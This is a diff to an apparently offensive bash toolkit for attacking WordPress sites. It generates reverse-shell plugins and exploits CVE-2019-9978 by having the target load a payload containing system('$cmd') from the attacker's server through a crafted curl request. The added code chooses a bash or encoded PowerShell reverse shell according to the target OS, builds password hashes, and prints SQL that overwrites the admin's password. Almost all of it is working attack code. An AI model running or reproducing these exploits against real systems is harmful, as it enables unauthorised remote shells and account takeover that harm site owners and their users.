@@ -236,7 +236,7 @@ create_wp_plugin_reverse_shell() {
     mkdir -p $PWD/$plugin_name
     cp "$SCRIPTDIR/../php/wp-$plugin_name.php" $plugin_name/$plugin_name.php
     if [[ -z $cmd ]]; then
-        cmd=$(get_bash_reverse_shell)
+        get_default_wordpress_reverse_shell
     fi
     cmd=$(echo "$cmd" | sed -E 's/"/\\"/g')        
     cmd=$(escape_sed "$cmd")
@@ -343,7 +343,7 @@ perform_cve_2019_9978_() {
         return 1
     fi
     if [[ -z $cmd ]]; then
-        cmd=$(get_bash_reverse_shell)
+        get_default_wordpress_reverse_shell
     fi
     payload_txt_file="payload.txt"
     echo "<pre>system('$cmd')</pre>" > $payload_txt_file
@@ -507,7 +507,7 @@ perform_cve_2019_9978() {
     fi
     pushd "$cve_dir" || return 1
     if [[ -z $cmd ]]; then
-        cmd=$(get_bash_reverse_shell)
+        get_default_wordpress_reverse_shell
     fi
     local payload_txt_file="payload.txt"
     echo "<pre>" > $payload_txt_file
@@ -516,4 +516,37 @@ perform_cve_2019_9978() {
     payload_uri="http://$http_ip:$http_port/$cve_dir/$payload_txt_file"
     echo "payload_uri: $payload_uri"
     curl "$target_url/wp-admin/admin-post.php?swp_debug=load_options&swp_url=$payload_uri" $proxy_option
+}
+
+generate_wordpress_hash() {
+    if [[ -z "$password" ]]; then
+        echo "Password is not set."
+        return 1
+    fi
+    local wordpress_password=$password
+    cp $SCRIPTDIR/../php/wordpress_password_hash.php .
+    local php_password=$(escape_sed $wordpress_password)
+    sed -E -i "s/\{php_password\}/$php_password/g" wordpress_password_hash.php
+    password_hash=$(php wordpress_password_hash.php)
+    echo "$password_hash"
+}
+
+change_wordpress_admin_password() {
+    if [[ -z "$password" ]]; then
+        echo "Password is not set."
+        return 1
+    fi
+    generate_wordpress_hash    
+    echo "update wordpress.wp_users set user_pass='$password_hash' where user_login='admin';"
+    echo "update wordpress.dbo.wp_users set user_pass='$password_hash' where user_login='admin';"
+
+}
+
+get_default_wordpress_reverse_shell() {
+    if [[ -z $target_os ]] || [[ $target_os == *"linux"* ]]; then
+        cmd=$(get_bash_reverse_shell)
+    elif [[ $target_os == *"windows"* ]]; then
+        set_powershell_interactive_shell_memory
+        cmd=$(encode_powershell "$output_cmd")
+    fi
 }
